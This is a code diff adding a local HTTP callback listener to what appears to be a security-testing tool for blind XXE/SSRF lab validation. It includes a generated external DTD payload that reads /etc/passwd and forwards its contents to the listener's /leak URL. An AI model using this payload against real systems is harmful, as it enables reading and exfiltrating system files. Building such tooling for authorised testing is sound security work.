@@ -18,12 +18,160 @@ import os
 import secrets
 import subprocess
 import tempfile
+import threading
 import time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
+from urllib.parse import urlsplit
 
 
 class OOBError(RuntimeError):
     pass
+
+
+def _safe_label(label):
+    return "".join(c for c in str(label) if c.isalnum() or c in "-_")[:20]
+
+
+class LocalOOB:
+    """Local HTTP callback listener for blind XXE/SSRF lab validation.
+
+    Unlike :class:`OOB` this needs no external service: it binds a small HTTP
+    server and records every request it receives. The advertised base URL can
+    differ from the bind address when the target runs in a container
+    (for example ``host.docker.internal``).
+
+    Tokens ending in ``-dtd`` are answered with a small external DTD that reads
+    ``file:///etc/passwd`` and forwards it to ``/leak?<contents>`` so a target
+    that resolves external parameter entities produces a second, data-bearing
+    callback.
+    """
+
+    def __init__(self, bind="0.0.0.0", port=0, advertise=None, poll=0.2):
+        self.bind = bind
+        self.port = int(port)
+        self.advertise = advertise
+        self.poll = max(0.05, float(poll))
+        self.payload = None
+        self._server = None
+        self._thread = None
+        self._records = []
+        self._lock = threading.Lock()
+
+    def _dtd_for(self, path):
+        """Return an exfiltrating DTD for a ``*-dtd`` token, else None."""
+        token = path.strip("/").split("/")[0]
+        if not token.endswith("-dtd"):
+            return None
+        base = (self.advertise or "").rstrip("/")
+        return (
+            '<!ENTITY % file SYSTEM "file:///etc/passwd">\n'
+            '<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM '
+            f"'{base}/leak?{token}=%file;'>\">\n"
+            '%eval;\n%exfil;\n'
+        ).encode()
+
+    def start(self):
+        outer = self
+
+        class Handler(BaseHTTPRequestHandler):
+            def _handle(self, with_body):
+                length = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(length) if with_body and length else b""
+                with outer._lock:
+                    outer._records.append({
+                        "method": self.command,
+                        "path": self.path,
+                        "headers": dict(self.headers),
+                        "body": body[:4096].decode("utf-8", "replace"),
+                    })
+                dtd = outer._dtd_for(urlsplit(self.path).path)
+                if dtd is not None:
+                    self.send_response(200)
+                    self.send_header("Content-Type", "application/xml")
+                    self.send_header("Content-Length", str(len(dtd)))
+                    self.end_headers()
+                    self.wfile.write(dtd)
+                else:
+                    self.send_response(200)
+                    self.send_header("Content-Type", "text/plain")
+                    self.send_header("Content-Length", "2")
+                    self.end_headers()
+                    self.wfile.write(b"ok")
+
+            def do_GET(self):  # noqa: N802
+                self._handle(False)
+
+            def do_POST(self):  # noqa: N802
+                self._handle(True)
+
+            def log_message(self, *args):
+                pass
+
+        self._server = ThreadingHTTPServer((self.bind, self.port), Handler)
+        self._server.daemon_threads = True
+        self.port = self._server.server_address[1]
+        host = self.bind if self.bind not in ("0.0.0.0", "::") else "127.0.0.1"
+        self.advertise = (self.advertise.rstrip("/") if self.advertise
+                          else f"http://{host}:{self.port}")
+        self._thread = threading.Thread(target=self._server.serve_forever,
+                                        daemon=True)
+        self._thread.start()
+        self.payload = urlsplit(self.advertise).netloc
+        return self.payload
+
+    def token(self, label="probe"):
+        return f"{_safe_label(label)}-{secrets.token_hex(6)}"
+
+    def url(self, token):
+        if self.advertise is None:
+            raise OOBError("OOB not started")
+        return f"{self.advertise}/{token}"
+
+    def dtd_url(self, token):
+        """URL that serves an exfiltrating DTD for a ``*-dtd`` token."""
+        if not str(token).endswith("-dtd"):
+            token = f"{token}-dtd"
+        return self.url(token)
+
+    def host(self, token):
+        if self.advertise is None:
+            raise OOBError("OOB not started")
+        return urlsplit(self.advertise).netloc
+
+    def interactions(self):
+        with self._lock:
+            return list(self._records)
+
+    def wait(self, token, timeout=30):
+        needle = str(token).lower()
+        deadline = time.monotonic() + timeout
+        while time.monotonic() < deadline:
+            for item in self.interactions():
+                if needle in json.dumps(item).lower():
+                    return item
+            time.sleep(self.poll)
+        return None
+
+    def close(self):
+        self.stop()
+
+    def stop(self):
+        if self._server is not None:
+            self._server.shutdown()
+            self._server.server_close()
+            self._server = None
+        if self._thread is not None:
+            self._thread.join(timeout=2)
+            self._thread = None
+
+    def __enter__(self):
+        self.start()
+        return self
+
+    def __exit__(self, *exc):
+        self.stop()
+        return False
 
 
 class OOB:
@@ -62,7 +210,7 @@ class OOB:
         raise OOBError(f"interactsh registration failed; see {self.log_path}")
 
     def token(self, label="probe"):
-        safe = "".join(c for c in str(label) if c.isalnum() or c in "-_")[:20]
+        safe = _safe_label(label)
         return f"{safe}-{secrets.token_hex(6)}"
 
     def url(self, token):
